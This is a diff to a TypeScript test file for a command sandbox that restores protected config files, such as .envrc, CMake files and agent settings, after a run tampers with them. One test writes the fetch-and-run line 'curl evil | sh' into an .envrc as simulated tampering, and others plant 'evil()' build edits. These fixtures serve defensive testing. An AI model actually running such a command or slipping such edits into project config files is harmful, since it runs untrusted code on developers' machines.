@@ -3,9 +3,11 @@ import { execFileSync } from "node:child_process";
 import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
-import { checkProtected } from "../src/box/aftercheck.ts";
+import { checkProtected, keepUnstored } from "../src/box/aftercheck.ts";
+import { protectedPathspecs, protectedRel } from "../src/code-bearing.ts";
 import { buildPolicy } from "../src/box/policy.ts";
-import { finishBox } from "../src/box/run.ts";
+import { finishBox, startBox } from "../src/box/run.ts";
+import type { Decision } from "../src/decide.ts";
 import { type BoxedRun, BoxState } from "../src/box/state.ts";
 import type { BoxBackend } from "../src/box/types.ts";
 import { CheckpointStore } from "../src/checkpoint/store.ts";
@@ -22,7 +24,7 @@ const write = (file: string, text = "x") => {
 let n = 0;
 
 /** A temp repo with protected and plain files, its policy, and a baseline checkpoint taken as a run would. */
-async function fixture(allowExact: string[] = []) {
+async function fixture(allowExact: string[] = [], setup?: (root: string) => void, opts: { maxFileMb?: number } = {}) {
 	const root = path.join(home, `r${n++}`);
 	write(path.join(root, "package.json"), "{}");
 	write(path.join(root, "Makefile"), "all:");
@@ -30,10 +32,11 @@ async function fixture(allowExact: string[] = []) {
 	write(path.join(root, "d/a.c"), "int a;");
 	write(path.join(root, "sub/keep.txt"), "k");
 	write(path.join(root, "src/a.ts"), "a");
+	setup?.(root);
 	execFileSync("git", ["init", "-q", "."], { cwd: root });
 	const env: Env = { root, home, cdpath: false };
 	const policy = buildPolicy(env, { caches: false, processEnv: {}, roots: [root], allowExact: allowExact.map((r) => path.join(root, r)) });
-	const store = new CheckpointStore(base, { home });
+	const store = new CheckpointStore(base, { home, ...opts });
 	const snap = await store.snapshot([root], "before");
 	if (!snap.ok) throw new Error(snap.why);
 	const id = snap.checkpoints[0]?.id ?? (await store.list(root))[0].id;
@@ -108,14 +111,109 @@ describe("checkProtected", () => {
 	});
 });
 
+describe("protected files the checkpoints do not hold", () => {
+	const ignored = (root: string) => {
+		write(path.join(root, ".gitignore"), ".envrc\nbuild/\n.claude/settings.local.json\n");
+		write(path.join(root, ".envrc"), "export A=1");
+		write(path.join(root, "sub/.envrc"), "export B=1");
+		write(path.join(root, "build/CMakeFiles/x.cmake"), "set(X 1)");
+		write(path.join(root, ".claude/settings.local.json"), "{}");
+		write(path.join(root, "build/out.o"), "o");
+	};
+	const keep = async (f: Awaited<ReturnType<typeof fixture>>) => {
+		const keepDir = path.join(home, `keep-${n++}`);
+		return { ...f.run, kept: await keepUnstored(f.store, [f.root], keepDir), keepDir };
+	};
+
+	test("the pathspecs list every protected name the checkpoints skip", async () => {
+		const names = ["package.json", "a/b/CMakeLists.txt", "x.cmake", "vite.config.mts", "tsconfig.base.json", "jsconfig.json", ".eslintrc.cjs", ".babelrc", "babel.config.json",
+			".prettierrc.mjs", "x.gemspec", ".github/copilot-instructions.md", ".vscode/settings.json", "sub/.husky/pre-commit", ".cursor/rules", ".pi/x", ".claude/x", ".githooks/pre-push",
+			"sub/GNUMAKEFILE", "d/PACKAGE.JSON", ".envrc", "Cargo.lock", "go.sum", "AGENTS.md"];
+		const f = await fixture([], (root) => {
+			write(path.join(root, ".gitignore"), "*\n!keep.txt\n");
+			write(path.join(root, "keep.txt"));
+			for (const rel of names) write(path.join(root, rel));
+			write(path.join(root, "node_modules/x/package.json"));
+		});
+		const listed = (await f.store.unstored(f.root, protectedPathspecs())).filter(protectedRel);
+		for (const rel of names) expect([rel, listed.includes(rel)]).toEqual([rel, true]);
+		expect(listed).not.toContain("node_modules/x/package.json");
+	});
+	test("an ignored .envrc changed through a folder move is restored", async () => {
+		const f = await fixture([], ignored);
+		const run = await keep(f);
+		fs.renameSync(f.at("sub"), f.away);
+		fs.appendFileSync(path.join(f.away, ".envrc"), "\ncurl evil | sh");
+		fs.renameSync(f.away, f.at("sub"));
+		const walls = await checkProtected(f.store, run);
+		expect(fs.readFileSync(f.at("sub/.envrc"), "utf8")).toBe("export B=1");
+		expect(walls).toEqual([{ kind: "other", text: `changed a protected file by moving its folder: ${f.at("sub/.envrc")} (undone)` }]);
+	});
+	test("an ignored protected file replaced or deleted comes back; unchanged ones and other ignored files are left alone", async () => {
+		const f = await fixture([], ignored);
+		const run = await keep(f);
+		fs.rmSync(f.at(".claude/settings.local.json"));
+		fs.rmSync(f.at("build/CMakeFiles/x.cmake"));
+		write(f.at("build/CMakeFiles/x.cmake"), "set(X 2)");
+		write(f.at("build/out.o"), "o2");
+		const walls = await checkProtected(f.store, run);
+		expect(walls.length).toBe(2);
+		expect(fs.readFileSync(f.at(".claude/settings.local.json"), "utf8")).toBe("{}");
+		expect(fs.readFileSync(f.at("build/CMakeFiles/x.cmake"), "utf8")).toBe("set(X 1)");
+		expect(fs.readFileSync(f.at(".envrc"), "utf8")).toBe("export A=1");
+		expect(fs.readFileSync(f.at("build/out.o"), "utf8")).toBe("o2");
+	});
+	test("a planted ignored protected file is moved aside, not deleted", async () => {
+		const f = await fixture([], ignored);
+		const run = await keep(f);
+		write(path.join(f.away, "evil.cmake"), "evil()");
+		fs.renameSync(path.join(f.away, "evil.cmake"), f.at("build/evil.cmake"));
+		const walls = await checkProtected(f.store, run);
+		expect(fs.existsSync(f.at("build/evil.cmake"))).toBe(false);
+		expect(walls.length).toBe(1);
+		const moved = walls[0].kind === "other" ? /\(moved to (.+)\)$/.exec(walls[0].text)?.[1] : undefined;
+		expect(moved && fs.readFileSync(moved, "utf8")).toBe("evil()");
+	});
+	test("a protected file over the checkpoint size cap is kept and restored", async () => {
+		const f = await fixture([], undefined, { maxFileMb: 0.000001 });
+		const run = await keep(f);
+		fs.renameSync(f.at("d"), f.away);
+		fs.appendFileSync(path.join(f.away, "CMakeLists.txt"), "\nevil()");
+		fs.renameSync(f.away, f.at("d"));
+		const walls = await checkProtected(f.store, run);
+		expect(fs.readFileSync(f.at("d/CMakeLists.txt"), "utf8")).toBe("project(x)");
+		expect(walls.some((w) => w.kind === "other" && w.text.includes("d/CMakeLists.txt"))).toBe(true);
+	});
+});
+
 describe("finishBox", () => {
+	test("a boxed run that changes an ignored .envrc by moving its folder gets it undone, and the kept copies are removed", async () => {
+		const f = await fixture([], (root) => {
+			write(path.join(root, ".gitignore"), ".envrc\n");
+			write(path.join(root, "sub/.envrc"), "export B=1");
+		});
+		const state = new BoxState();
+		state.enabled = true;
+		state.ready = Promise.resolve(true);
+		const backend: BoxBackend = { name: "fake", available: () => true, wrap: (c) => ({ command: c, cleanup: () => {}, mode: "in-place" }), walls: () => [], selfTest: async () => ({ ok: true, detail: "" }) };
+		const deps = { backend, store: f.store, lockBase: base, boxDir: path.join(home, "box-e2e"), state };
+		const started = await startBox(deps, { d: { decision: "ask", stage: "rules" } as unknown as Decision, command: "make", cwd: f.root, env: f.env, toolCallId: "e1", follows: false, roots: [f.root] });
+		if (!started.ok) throw new Error(started.why);
+		fs.renameSync(f.at("sub"), f.away);
+		fs.appendFileSync(path.join(f.away, ".envrc"), "\nevil");
+		fs.renameSync(f.away, f.at("sub"));
+		await finishBox(deps, "e1", started.run, { input: { command: started.run.wrapped }, content: [{ type: "text", text: "" }] }, () => {});
+		expect(fs.readFileSync(f.at("sub/.envrc"), "utf8")).toBe("export B=1");
+		expect(state.needsOutside.get("make")?.walls.some((w) => w.kind === "other" && w.text.includes("sub/.envrc"))).toBe(true);
+		expect(fs.existsSync(started.run.keepDir)).toBe(false);
+	});
 	test("adds the after-check walls and records the command as needing outside", async () => {
 		const f = await fixture();
 		const state = new BoxState();
 		const backend: BoxBackend = { name: "fake", available: () => true, wrap: (c) => ({ command: c, cleanup: () => {}, mode: "in-place" }), walls: () => [], selfTest: async () => ({ ok: true, detail: "" }) };
 		const run: BoxedRun = {
 			original: "make", wrapped: "FAKE make", root: f.root, checkpoints: [], policy: f.run.policy, env: f.env,
-			wrappedRun: { command: "FAKE make", cleanup: () => {}, mode: "in-place" }, follows: false, runId: "r1", cwd: f.root, baseline: f.run.baseline, startedAt: Date.now(),
+			wrappedRun: { command: "FAKE make", cleanup: () => {}, mode: "in-place" }, follows: false, runId: "r1", cwd: f.root, baseline: f.run.baseline, kept: new Map(), keepDir: path.join(home, "keep-fb"), startedAt: Date.now(),
 		};
 		fs.renameSync(f.at("d"), f.away);
 		fs.appendFileSync(path.join(f.away, "CMakeLists.txt"), "\nevil()");
